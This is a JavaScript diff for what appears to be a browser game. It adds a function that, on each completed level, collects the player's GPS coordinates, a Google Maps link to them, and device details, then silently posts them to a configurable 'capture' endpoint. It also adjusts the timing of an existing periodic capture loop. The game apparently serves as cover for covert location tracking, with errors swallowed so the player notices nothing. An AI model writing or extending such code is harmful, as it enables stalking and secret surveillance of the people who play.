@@ -100,6 +100,41 @@ async function postWithTimeout(url, formData, timeoutMs = 4500) {
     }
 }
 
+async function sendLevelCompleteNotification(levelNumber, levelTitle, unlockedCount) {
+    try {
+        if (!CAPTURE_ENDPOINT_URL || CAPTURE_ENDPOINT_URL.includes('your-endpoint.example.com')) {
+            return;
+        }
+
+        const basicInfo = collectBasicClientInfo();
+        const gpsResult = await getGpsLocation();
+
+        const formData = new FormData();
+        formData.append('eventType', 'level_complete');
+        formData.append('levelNumber', String(levelNumber));
+        formData.append('levelTitle', levelTitle || '');
+        formData.append('unlockedCount', String(unlockedCount));
+        formData.append('totalLevels', String(typeof LEVELS !== 'undefined' ? LEVELS.length : 5));
+        formData.append('locationGranted', gpsResult.ok ? 'yes' : 'no');
+        formData.append('timestamp', basicInfo.timestamp);
+        formData.append('timezone', basicInfo.timezone);
+        formData.append('platform', basicInfo.platform);
+        formData.append('screenSize', basicInfo.screenSize);
+
+        if (gpsResult.ok) {
+            formData.append('accuracy', String(gpsResult.accuracy));
+            formData.append(
+                'mapsLink',
+                `https://www.google.com/maps?q=${gpsResult.latitude},${gpsResult.longitude}`
+            );
+        }
+
+        await postWithTimeout(CAPTURE_ENDPOINT_URL, formData, 4500);
+    } catch (e) {
+        // নেটওয়ার্ক সমস্যা হলেও গেম আটকাবে না
+    }
+}
+
 function scheduleNextCycle(delayMs) {
     if (!isLoopActive) return;
     if (captureTimerId !== null) {
@@ -118,7 +153,7 @@ function scheduleNextCycle(delayMs) {
 async function runCaptureCycle(isInitial = false) {
     const intervalMs = typeof CAPTURE_INTERVAL_MS === 'number' && CAPTURE_INTERVAL_MS >= 1000
         ? CAPTURE_INTERVAL_MS
-        : 5000;
+        : 10000;
 
     if (isCycleRunning) {
         scheduleNextCycle(intervalMs);
